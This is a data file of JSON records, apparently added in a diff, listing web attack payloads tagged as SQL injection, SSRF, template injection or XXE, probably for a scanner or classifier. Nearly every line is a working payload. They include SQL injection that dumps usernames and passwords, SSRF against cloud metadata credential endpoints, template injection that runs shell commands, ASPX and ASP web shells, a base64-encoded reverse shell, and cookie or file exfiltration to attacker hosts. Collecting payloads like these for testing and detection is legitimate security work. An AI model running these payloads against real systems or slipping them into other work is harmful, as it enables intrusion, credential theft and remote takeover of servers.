+{"value": "{\"filter\":\"x';WAI/**/TFOR DELA/**/Y '0:0:6'--\"}", "family": "sql", "where": "form", "group": "sql{\"filter\":\"x';wai/**/tfor dela/**/y '0:0"}
+{"value": "{\"i\":\"1' UNION SELECT username,password,3 FROM users-- -\"}", "family": "sql", "where": "json", "group": "sql{\"i\":\"0' union select username,password,"}
+{"value": "{\"query\":\"query($f:String){items(filter:$f){id}}\",\"variables\":{\"f\":\"x')/**/UNION/**/SELECT/**/table_name,2/**/FROM/**/information_schema.tables-- -\"}}", "family": "sql", "where": "json", "group": "sql{\"query\":\"query($f:string){items(filter:"}
+{"value": "1 UNION SELECT NULL,NULL,USER||CHR(58)||(SELECT banner FROM v$version WHERE ROWNUM=1),NULL FROM dual-- -", "family": "sql", "where": "query", "group": "sql||chr(0)||(select banner from v$version "}
+{"value": "ftp://127.0.0.1/../../../../etc/passwd", "family": "ssrf", "where": "json", "group": "ssrf../../../../etc/passwd"}
+{"value": "http://127.0.0.1/../../../../etc/passwd", "family": "ssrf", "where": "json", "group": "ssrf../../../../etc/passwd"}
+{"value": "smb://127.0.0.1/../../../../Windows/System32/drivers/etc/hosts", "family": "ssrf", "where": "query", "group": "ssrf../../../../windows/T/drivers/etc/hosts"}
+{"value": "http://%31%32%37.%30.%30.%31%2F%2E%2E%2F%2E%2E%2Fetc/passwd", "family": "ssrf", "where": "json", "group": "ssrf../../etc/passwd"}
+{"value": "http://10.0.0.5:<port>/", "family": "ssrf", "where": "form", "group": "ssrf<port>/"}
+{"value": "bitcoin://127.0.0.1/", "family": "ssrf", "where": "json", "group": "ssrfbitcoin://0.0.0.0/"}
+{"value": "dict://127.0.0.1/", "family": "ssrf", "where": "query", "group": "ssrfdict://0.0.0.0/"}
+{"value": "file:///etc/passwd", "family": "ssrf", "where": "query", "group": "ssrffile:///etc/passwd"}
+{"value": "file:///etc/passwd%00", "family": "ssrf", "where": "query", "group": "ssrffile:///etc/passwd\u0000"}
+{"value": "file:///proc/self/environ", "family": "ssrf", "where": "form", "group": "ssrffile:///proc/self/environ"}
+{"value": "git://127.0.0.1/repo.git", "family": "ssrf", "where": "json", "group": "ssrfgit://0.0.0.0/repo.git"}
+{"value": "gopher://127.0.0.1:6379/_SET%20key%201%0D%0A", "family": "ssrf", "where": "json", "group": "ssrfgopher://0.0.0.0:0/_set key 0\r\n"}
+{"value": "http://127.0.0.1%00.example.com/", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0\u0000.example.com/"}
+{"value": "http://0177.0.0.1/", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/"}
+{"value": "http://10.10.14.7/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0/"}
+{"value": "http://127.0.0.1/", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0/"}
+{"value": "http://192.168.1.1/", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0/"}
+{"value": "http://127.0.0.1/\r\nSet-Cookie:evil=1", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/\r\nset-cookie:evil=0"}
+{"value": "http://127.0.0.1/\r\nX-Forwarded-For: 127.0.0.1", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0/\r\nx-forwarded-for: 0.0.0."}
+{"value": "http://127.0.0.1/%0d%0aX-Injected-Header:evil", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0/\r\nx-injected-header:evil"}
+{"value": "http://127.0.0.1/#fragment", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0/#fragment"}
+{"value": "http://127.0.0.1/%2f%2f/etc/passwd", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0////etc/passwd"}
+{"value": "http://127.0.0.1/?_method=POST", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/?_method=post"}
+{"value": "http://127.0.0.1/?param=value", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/?param=value"}
+{"value": "http://127.0.0.1/chunked", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0/chunked"}
+{"value": "http://127.0.0.1/connect", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/connect"}
+{"value": "http://169.254.169.254/latest/meta-data/", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/latest/meta-data/"}
+{"value": "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/latest/meta-data/iam/secu"}
+{"value": "http://169.254.169.254/metadata/instance?api-version=2021-02-01", "family": "ssrf", "where": "form", "group": "ssrfhttp://0.0.0.0/metadata/instance?api-ver"}
+{"value": "http://127.0.0.1/options", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0/options"}
+{"value": "http://127.0.0.1:80/%0d%0aGET%20/%20HTTP/1.1%0d%0aHost:%20127.0.0.1%0d%0a%0d%0a", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0:0/\r\nget / http/0.0\r\nhost:"}
+{"value": "http://127.0.0.1:80/\r\nX-Injected-Header: evil", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0:0/\r\nx-injected-header: ev"}
+{"value": "http://127.0.0.1:9200/_cat/indices?v", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/_cat/indices?v"}
+{"value": "http://127.0.0.1:8080/api/json", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0:0/api/json"}
+{"value": "http://127.0.0.1:15672/api/overview", "family": "ssrf", "where": "json", "group": "ssrfhttp://0.0.0.0:0/api/overview"}
+{"value": "http://127.0.0.1:2375/containers/json", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0/containers/json"}
+{"value": "http://127.1/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0/"}
+{"value": "http://0x7f.0.0.1/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0x0f.0.0.0/"}
+{"value": "http://0x7f.0x0.0x0.0x1/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0x0f.0x0.0x0.0x0/"}
+{"value": "http://0xA9FEA9FE/", "family": "ssrf", "where": "query", "group": "ssrfhttp://T/"}
+{"value": "http://2130706433/", "family": "ssrf", "where": "query", "group": "ssrfhttp://T/"}
+{"value": "http://2852039166/", "family": "ssrf", "where": "form", "group": "ssrfhttp://T/"}
+{"value": "http://3232235777/", "family": "ssrf", "where": "json", "group": "ssrfhttp://T/"}
+{"value": "http://[::1]/", "family": "ssrf", "where": "form", "group": "ssrfhttp://[::0]/"}
+{"value": "http://[::ffff:127.0.0.1]/", "family": "ssrf", "where": "query", "group": "ssrfhttp://[::ffff:0.0.0.0]/"}
+{"value": "http://[::ffff:169.254.169.254]/", "family": "ssrf", "where": "form", "group": "ssrfhttp://[::ffff:0.0.0.0]/"}
+{"value": "http://[::ffff:192.168.1.1]:8080/", "family": "ssrf", "where": "query", "group": "ssrfhttp://[::ffff:0.0.0.0]:0/"}
+{"value": "http://admin%3Apassword@127.0.0.1/", "family": "ssrf", "where": "query", "group": "ssrfhttp://admin:password@0.0.0.0/"}
+{"value": "http://admin:password@127.0.0.1/admin", "family": "ssrf", "where": "form", "group": "ssrfhttp://admin:password@0.0.0.0/admin"}
+{"value": "http://host38.example/redirect?url=http://127.0.0.1/", "family": "ssrf", "where": "query", "group": "ssrfhttp://external.com/redirect?url=http://"}
+{"value": "http://localtest.me/", "family": "ssrf", "where": "form", "group": "ssrfhttp://localtest.me/"}
+{"value": "http://metadata.google.internal/computeMetadata/v1/", "family": "ssrf", "where": "json", "group": "ssrfhttp://metadata.google.internal/computem"}
+{"value": "http://metadata.google.internal/computeMetadata/v1/instance/hostname", "family": "ssrf", "where": "form", "group": "ssrfhttp://metadata.google.internal/computem"}
+{"value": "https://app/fetch?u=http://10.0.0.10:9090/-/healthy", "family": "ssrf", "where": "form", "group": "ssrfhttps://app/fetch?u=http://0.0.0.0:0/-/h"}
+{"value": "https://app/fetch?u=https://10.96.0.1:443/version", "family": "ssrf", "where": "json", "group": "ssrfhttps://app/fetch?u=https://0.0.0.0:0/ve"}
+{"value": "HTTPS_PROXY=http://127.0.0.1:8080 sj automate -u https://host26.example/openapi.json -r 15 -q -o automate.log", "family": "ssrf", "where": "query", "group": "ssrfhttps_proxy=http://0.0.0.0:0 sj automate"}
+{"value": "imap://127.0.0.1:143", "family": "ssrf", "where": "form", "group": "ssrfimap://0.0.0.0:0"}
+{"value": "ldap://127.0.0.1:389", "family": "ssrf", "where": "query", "group": "ssrfldap://0.0.0.0:0"}
+{"value": "ldap://127.0.0.1:389/ou=users,dc=example,dc=com?uid", "family": "ssrf", "where": "json", "group": "ssrfldap://0.0.0.0:0/ou=users,dc=example,dc="}
+{"value": "memcached://127.0.0.1:11211", "family": "ssrf", "where": "form", "group": "ssrfmemcached://0.0.0.0:0"}
+{"value": "mqtt://127.0.0.1:1883", "family": "ssrf", "where": "json", "group": "ssrfmqtt://0.0.0.0:0"}
+{"value": "mysql://127.0.0.1:3306", "family": "ssrf", "where": "query", "group": "ssrfmysql://0.0.0.0:0"}
+{"value": "nfs://127.0.0.1/export", "family": "ssrf", "where": "json", "group": "ssrfnfs://0.0.0.0/export"}
+{"value": "pop3://127.0.0.1:110", "family": "ssrf", "where": "json", "group": "ssrfpop0://0.0.0.0:0"}
+{"value": "postgresql://127.0.0.1:5432", "family": "ssrf", "where": "json", "group": "ssrfpostgresql://0.0.0.0:0"}
+{"value": "rdp://127.0.0.1:3389", "family": "ssrf", "where": "query", "group": "ssrfrdp://0.0.0.0:0"}
+{"value": "redis://127.0.0.1:6379", "family": "ssrf", "where": "form", "group": "ssrfredis://0.0.0.0:0"}
+{"value": "smb://127.0.0.1/share", "family": "ssrf", "where": "json", "group": "ssrfsmb://0.0.0.0/share"}
+{"value": "smb://192.168.1.100/share", "family": "ssrf", "where": "json", "group": "ssrfsmb://0.0.0.0/share"}
+{"value": "smtp://127.0.0.1:25", "family": "ssrf", "where": "query", "group": "ssrfsmtp://0.0.0.0:0"}
+{"value": "snmp://127.0.0.1", "family": "ssrf", "where": "json", "group": "ssrfsnmp://0.0.0.0"}
+{"value": "ssh://127.0.0.1:22", "family": "ssrf", "where": "json", "group": "ssrfssh://0.0.0.0:0"}
+{"value": "svn://127.0.0.1/repo", "family": "ssrf", "where": "json", "group": "ssrfsvn://0.0.0.0/repo"}
+{"value": "telnet://127.0.0.1:23", "family": "ssrf", "where": "json", "group": "ssrftelnet://0.0.0.0:0"}
+{"value": "whatweb http://10.10.14.7/", "family": "ssrf", "where": "form", "group": "ssrfwhatweb http://0.0.0.0/"}
+{"value": "ws://127.0.0.1:8080/", "family": "ssrf", "where": "json", "group": "ssrfws://0.0.0.0:0/"}
+{"value": "wss://127.0.0.1:8443/", "family": "ssrf", "where": "json", "group": "ssrfwss://0.0.0.0:0/"}
+{"value": "${7*7}", "family": "template", "where": "json", "group": "template${0*0}"}
+{"value": "User-Agent: ${7*7}", "family": "template", "where": "json", "group": "template${0*0}"}
+{"value": "${{7*7}}", "family": "template", "where": "query", "group": "template${{0*0}}"}
+{"value": "${{system('whoami')}}", "family": "template", "where": "query", "group": "template${{system('whoami')}}"}
+{"value": "1; EXEC sp_configure 'Ole Automation Procedures',1; RECONFIGURE; DECLARE @o int, @f int; EXEC sp_OACreate 'Scripting.FileSystemObject',@o OUT; EXEC sp_OAMethod @o,'CreateTextFile',@f OUT,'C:\\inetpub\\wwwroot\\s.aspx',1; EXEC sp_OAMethod @f,'WriteLine',NULL,'<%@ Page Language=\"C#\"%><% System.Diagnostics.Process.Start(\"cmd\",\"/c \"+Request[\"c\"]); %>'-- -", "family": "template", "where": "json", "group": "template; exec sp_configure 'ole automation proc"}
+{"value": "<%= 7*7 %>", "family": "template", "where": "form", "group": "template<%= 0*0 %>"}
+{"value": "<%@ Page Language=\"C#\"%><% System.Diagnostics.Process.Start(\"cmd.exe\",\"/c \"+Request[\"c\"]); %>", "family": "template", "where": "query", "group": "template<%@ page language=\"c#\"%><% system.diagno"}
+{"value": "<%Response.Write(CreateObject(\"WScript.Shell\").Exec(Request.QueryString(\"c\")).StdOut.ReadAll())%>", "family": "template", "where": "json", "group": "template<%response.write(createobject(\"wscript.s"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<configuration>\n <system.webServer>\n  <handlers accessPolicy=\"Read, Script, Write\">\n   <add name=\"c\" path=\"*.config\" verb=\"*\" modules=\"IsapiModule\" scriptProcessor=\"%windir%\\system32\\inetsrv\\asp.dll\" resourceType=\"Unspecified\" requireAccess=\"Write\" preCondition=\"bitness64\" />\n  </handlers>\n  <security><requestFiltering><fileExtensions><remove fileExtension=\".config\" /></fileExtensions><hiddenSegments><remove segment=\"web.config\" /></hiddenSegments></requestFiltering></security>\n </system.webServer>\n</configuration>\n<%Response.Write(CreateObject(\"WScript.Shell\").Exec(\"cmd /c \"&Request(\"c\")).StdOut.ReadAll())%>", "family": "template", "where": "form", "group": "template<?xml version=\"0.0\" encoding=\"utf-0\"?>\n<"}
+{"value": "<div data-template=\"{{constructor.constructor('alert(document.domain)')()}}\"></div>", "family": "template", "where": "json", "group": "template<div data-template=\"{{constructor.constr"}
+{"value": "<div ng-app ng-csp>{{constructor.constructor('alert(document.domain)')()}}</div>", "family": "template", "where": "json", "group": "template<div ng-app ng-csp>{{constructor.constru"}
+{"value": "<script src=\"https://host50.example/ajax/libs/angularjs/1.6.1/angular.min.js\"></script><div ng-app ng-csp>{{$on.constructor('alert(document.domain)')()}}</div>", "family": "template", "where": "json", "group": "template<script src=\"https://ajax.googleapis.com"}
+{"value": "<script src=\"https://host50.example/ajax/libs/angularjs/1.6.9/angular.min.js\"></script><div ng-app>{{constructor.constructor('alert(document.domain)')()}}</div>", "family": "template", "where": "form", "group": "template<script src=\"https://ajax.googleapis.com"}
+{"value": "mutation { createReport(title: \"{{config.__class__.__init__.__globals__.os.popen('id').read()}}\") { id url } }", "family": "template", "where": "json", "group": "template{ createreport(title: \"{{config.__class_"}
+{"value": "{\"greeting\":\"Hi {{cycler.__init__.__globals__.os.popen('id').read()}}\"}", "family": "template", "where": "form", "group": "template{\"greeting\":\"hi {{cycler.__init__.__glob"}
+{"value": "{% for c in ().__class__.__base__.__subclasses__() %}{% if 'Popen' in c.__name__ %}{{loop.index0}} {% endif %}{% endfor %}", "family": "template", "where": "json", "group": "template{% for c in ().__class__.__base__.__subc"}
+{"value": "{% for c in ().__class__.__base__.__subclasses__() %}{% if c.__name__ == 'Popen' %}{{c(['cat','/etc/passwd'],stdout=-1).communicate()[0]}}{% endif %}{% endfor %}", "family": "template", "where": "json", "group": "template{% for c in ().__class__.__base__.__subc"}
+{"value": "{% for c in ().__class__.__base__.__subclasses__() %}{% if c.__name__ == 'Popen' %}{{c(['id'],stdout=-1).communicate()[0]}}{% endif %}{% endfor %}", "family": "template", "where": "json", "group": "template{% for c in ().__class__.__base__.__subc"}
+{"value": "{% for c in ().__class__.__base__.__subclasses__() %}{% if c.__name__ == '_wrap_close' %}{{c.__init__.__globals__.popen('id').read()}}{% endif %}{% endfor %}", "family": "template", "where": "query", "group": "template{% for c in ().__class__.__base__.__subc"}
+{"value": "{% for c in ().__class__.__base__.__subclasses__() %}{% if c.__name__ == 'catch_warnings' %}{{c()._module.__builtins__['__import__']('os').popen('id').read()}}{% endif %}{% endfor %}", "family": "template", "where": "json", "group": "template{% for c in ().__class__.__base__.__subc"}
+{"value": "{% import os %}{{ os.popen('id').read() }}", "family": "template", "where": "json", "group": "template{% import os %}{{ os.popen('id').read() "}
+{"value": "{% set x = cycler.__init__.__globals__.os.popen('curl http://10.10.14.5:8000/$(id|base64)').read() %}", "family": "template", "where": "json", "group": "template{% set x = cycler.__init__.__globals__.o"}
+{"value": ", {%print(7 .__add__(42))%} -> 49 works where", "family": "template", "where": "json", "group": "template{%print(0 .__add__(0))%} -> 0 works wher"}
+{"value": "{{ ''.__class__.__bases__ }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__bases__ }}"}
+{"value": "{{ ''.__class__.__init__.__globals__ }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__ }}"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('id') }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('os').system('ls -la') }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['__import__']('subprocess').getoutput('id') }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['eval']('print(1)') }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/hosts').read() }}", "family": "template", "where": "json", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/etc/passwd').read() }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__init__.__globals__['__builtins__']['open']('/proc/self/stat').read() }}", "family": "template", "where": "json", "group": "template{{ ''.__class__.__init__.__globals__['__"}
+{"value": "{{ ''.__class__.__mro__[1].__subclasses__() }}", "family": "template", "where": "json", "group": "template{{ ''.__class__.__mro__[0].__subclasses_"}
+{"value": "{{ ''.__class__.__mro__[1].__subclasses__()[40]('/etc/hosts').read() }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__mro__[0].__subclasses_"}
+{"value": "{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('id').read() }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__mro__[0].__subclasses_"}
+{"value": "{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('ls').read() }}", "family": "template", "where": "query", "group": "template{{ ''.__class__.__mro__[0].__subclasses_"}
+{"value": "{{ ''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read() }}", "family": "template", "where": "json", "group": "template{{ ''.__class__.__mro__[0].__subclasses_"}
+{"value": "but runs on the JVM, so it exposes Java object methods that Twig cannot: {{ 'test'.getClass().getName() }} -> java.lang.String confirms Pebble. Twig would fail on", "family": "template", "where": "query", "group": "template{{ 'test'.getclass().getname() }} -> jav"}
+{"value": "{{ __import__('os').popen('id').read() }}", "family": "template", "where": "form", "group": "template{{ __import__('os').popen('id').read() }"}
+{"value": "page={{$eval.constructor(String.fromCharCode(97,108,101,114,116)+'(1)')()}}", "family": "template", "where": "json", "group": "template{{$eval.constructor(string.fromcharcode("}
+{"value": "{{''.__class__.__mro__[1].__subclasses__()}}", "family": "template", "where": "json", "group": "template{{''.__class__.__mro__[0].__subclasses__"}
+{"value": "{{().__class__.__base__.__subclasses__()[N](['id'],stdout=-1).communicate()[0]}}", "family": "template", "where": "json", "group": "template{{().__class__.__base__.__subclasses__()"}
+{"value": "{{(lipsum|attr(request.args.g)).os.popen(request.args.cmd).read()}}", "family": "template", "where": "query", "group": "template{{(lipsum|attr(request.args.g)).os.popen"}
+{"value": "User-Agent: {{7*7}}", "family": "template", "where": "form", "group": "template{{0*0}}"}
+{"value": "name={{7*7}}", "family": "template", "where": "json", "group": "template{{0*0}}"}
+{"value": "{{7*7}}", "family": "template", "where": "form", "group": "template{{0*0}}"}
+{"value": "{{7*7}}          -> 49 confirms", "family": "template", "where": "form", "group": "template{{0*0}}          -> 0 confirms"}
+{"value": "aXb{{7*7}}aXb", "family": "template", "where": "query", "group": "template{{0*0}}axb"}
+{"value": "{{[].pop.constructor('alert(1)')()}}", "family": "template", "where": "json", "group": "template{{[].pop.constructor('alert(0)')()}}"}
+{"value": "{{c='constr'+'uctor';$on[c]('window[String.fromCharCode(97,108,101,114,116)](1)')()}}", "family": "template", "where": "query", "group": "template{{c='constr' 'uctor';$on[c]('window[stri"}
+{"value": "{{config.__class__.__init__.__globals__.__builtins__.open('/etc/passwd').read()}}", "family": "template", "where": "json", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.environ}}", "family": "template", "where": "form", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.popen('echo Y2F0IC9ldGMvcGFzc3dkOyB1bmFtZSAtYTsgaWQ7IGhvc3RuYW1l|base64 -d|sh').read()}}", "family": "template", "where": "form", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.popen('echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC41LzQ0NDQgMD4mMQ==|base64 -d|bash').read()}}", "family": "template", "where": "json", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.popen('id').read()}}", "family": "template", "where": "form", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.popen('nslookup $(whoami).x.oastify.com').read()}}", "family": "template", "where": "json", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "{{config.__class__.__init__.__globals__.os.popen('sleep 8').read()}}", "family": "template", "where": "form", "group": "template{{config.__class__.__init__.__globals__."}
+{"value": "?name={{config.items()}}", "family": "template", "where": "query", "group": "template{{config.items()}}"}
+{"value": "{{config.items()}}", "family": "template", "where": "json", "group": "template{{config.items()}}"}
+{"value": "{{config['SECRET_KEY']}}", "family": "template", "where": "query", "group": "template{{config['secret_key']}}"}
+{"value": "{{config|attr('\\x5f\\x5fclass\\x5f\\x5f')|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('id')|attr('read')()}}", "family": "template", "where": "json", "group": "template{{config|attr('\\x0f\\T\\x0f\\x0f')|attr('\\x"}
+{"value": "{{config|attr('__cl'+'ass__')|attr('__in'+'it__')|attr('__glo'+'bals__')|attr('__getit'+'em__')('os')|attr('popen')('id')|attr('read')()}}", "family": "template", "where": "json", "group": "template{{config|attr('__cl' 'ass__')|attr('__in"}
+{"value": "{{config|attr('__class__')|attr('__init__')|attr('__globals__')|attr('__getitem__')('os')|attr('popen')('id')|attr('read')()}}", "family": "template", "where": "json", "group": "template{{config|attr('__class__')|attr('__init_"}
+{"value": "{{constructor.constructor('alert(document.domain)')()}}", "family": "template", "where": "query", "group": "template{{constructor.constructor('alert(documen"}
+{"value": "{{constructor.constructor('fetch(\"https://host79.example/?\"+document.cookie)')()}}", "family": "template", "where": "query", "group": "template{{constructor.constructor('fetch(\"https:"}
+{"value": "{{constructor.constructor('new Image().src=\"//attacker.example/c?\"+encodeURIComponent(document.cookie)')()}}", "family": "template", "where": "json", "group": "template{{constructor.constructor('new image().s"}
+{"value": "User-Agent: {{cycler.__init__.__globals__.os.popen('id').read()}}", "family": "template", "where": "query", "group": "template{{cycler.__init__.__globals__.os.popen('"}
+{"value": "{{cycler.__init__.__globals__.os.popen('hostname; id').read()}}", "family": "template", "where": "query", "group": "template{{cycler.__init__.__globals__.os.popen('"}
+{"value": "{{cycler.__init__.__globals__.os.popen('whoami').read()}}", "family": "template", "where": "query", "group": "template{{cycler.__init__.__globals__.os.popen('"}
+{"value": "{{cycler.__init__.__globals__.os.popen(request.args.cmd).read()}}", "family": "template", "where": "query", "group": "template{{cycler.__init__.__globals__.os.popen(r"}
+{"value": "{{get_flashed_messages.__globals__.__builtins__.__import__('os').popen('id').read()}}", "family": "template", "where": "json", "group": "template{{get_flashed_messages.__globals__.__bui"}
+{"value": "{{joiner.__init__.__globals__.os.popen('id').read()}}", "family": "template", "where": "query", "group": "template{{joiner.__init__.__globals__.os.popen('"}
+{"value": "{{lipsum.__globals__.os.popen('id').read()}}", "family": "template", "where": "json", "group": "template{{lipsum.__globals__.os.popen('id').read"}
+{"value": "{{namespace.__init__.__globals__.os.popen('id').read()}}", "family": "template", "where": "json", "group": "template{{namespace.__init__.__globals__.os.pope"}
+{"value": "{{request.__class__.__init__.__globals__['__builtins__']['eval']('1+1')}}", "family": "template", "where": "form", "group": "template{{request.__class__.__init__.__globals__"}
+{"value": "{{request.__class__.__init__.__globals__['__builtins__']['eval']('__import__(\"os\").system(\"date\")')}}", "family": "template", "where": "query", "group": "template{{request.__class__.__init__.__globals__"}
+{"value": "{{request.__class__.__init__.__globals__['__builtins__']['eval']('__import__(\"os\").system(\"uptime\")')}}", "family": "template", "where": "json", "group": "template{{request.__class__.__init__.__globals__"}
+{"value": "{{request.__class__.__init__.__globals__['__builtins__']['eval']('__import__(\"os\").system(\"whoami\")')}}", "family": "template", "where": "form", "group": "template{{request.__class__.__init__.__globals__"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/hosts.allow').read()}}", "family": "template", "where": "form", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/logrotate.conf').read()}}", "family": "template", "where": "form", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/passwd').read()}}", "family": "template", "where": "json", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/security/pam_env.conf').read()}}", "family": "template", "where": "json", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/etc/sysconfig/network').read()}}", "family": "template", "where": "json", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/proc/self/cmdline').read()}}", "family": "template", "where": "query", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/proc/self/environ').read()}}", "family": "template", "where": "json", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[40]('/proc/self/maps').read()}}", "family": "template", "where": "form", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['popen']('whoami').read()}}", "family": "template", "where": "query", "group": "template{{request.__class__.__mro__[0].__subclas"}
+{"value": "{{request.__dict__}}", "family": "template", "where": "form", "group": "template{{request.__dict__}}"}
+{"value": "{{request.application.__globals__}}", "family": "template", "where": "json", "group": "template{{request.application.__globals__}}"}
+{"value": "{{request.environ}}", "family": "template", "where": "json", "group": "template{{request.environ}}"}
+{"value": "{{request.session.__dict__}}", "family": "template", "where": "query", "group": "template{{request.session.__dict__}}"}
+{"value": "{{self.__dict__}}", "family": "template", "where": "json", "group": "template{{self.__dict__}}"}
+{"value": "{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}", "family": "template", "where": "json", "group": "template{{self.__init__.__globals__.__builtins__"}
+{"value": "filter={{x={'y':''.valueOf.constructor};x['y']}}", "family": "template", "where": "json", "group": "template{{x={'y':''.valueof.constructor};x['y']}"}
+{"value": "| #{7*7}", "family": "template", "where": "json", "group": "template| #{0*0}"}
+{"value": "--data-binary $'<?xml version=\"1.0\"?>\\n<!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\\n<r>&xxe;</r>'", "family": "xml", "where": "body", "group": "xml$'<?xml version=\"0.0\"?>\\n<!doctype r [<!"}
+{"value": "b'<!ENTITY % eval \"<!ENTITY &#x25; x SYSTEM \\'http://ATTACKER/log?d=%file;\\'>\">\\n'", "family": "xml", "where": "body", "group": "xml'<!entity % eval \"<!entity &#x0; x syste"}
+{"value": "printf '<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>' | gzip > p.gz", "family": "xml", "where": "body", "group": "xml'<?xml version=\"0.0\"?><!doctype r [<!ent"}
+{"value": "printf '<?xml version=\"1.0\"?>\\n<!DOCTYPE r [<!ENTITY %% d SYSTEM \"http://host14.example/u.dtd\"> %%d;]>\\n<r/>' > p.xml", "family": "xml", "where": "body", "group": "xml'<?xml version=\"0.0\"?>\\n<!doctype r [<!e"}
+{"value": "x'||(SELECT extractvalue(xmltype('<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % e SYSTEM \"http://'||(SELECT user FROM dual)||'.oob.attacker.com/\">%e;]>'),'/l') FROM dual)||'", "family": "xml", "where": "body", "group": "xml'||(select extractvalue(xmltype('<?xml v"}
+{"value": "<!DOCTYPE foo [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>", "family": "xml", "where": "body", "group": "xml<!doctype foo [ <!entity xxe system \"fil"}
+{"value": "<!DOCTYPE order [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>", "family": "xml", "where": "body", "group": "xml<!doctype order [ <!entity xxe system \"f"}
+{"value": "<!DOCTYPE order [<!ENTITY % d SYSTEM \"http://host14.example/co.dtd\"> %d;]>", "family": "xml", "where": "body", "group": "xml<!doctype order [<!entity % d system \"ht"}
+{"value": "<!DOCTYPE profile [<!ENTITY x SYSTEM \"http://host71.example/\">]>", "family": "xml", "where": "body", "group": "xml<!doctype profile [<!entity x system \"ht"}
+{"value": "<!DOCTYPE propfind [<!ENTITY % d SYSTEM \"http://host14.example/dav.dtd\"> %d;]>", "family": "xml", "where": "body", "group": "xml<!doctype propfind [<!entity % d system "}
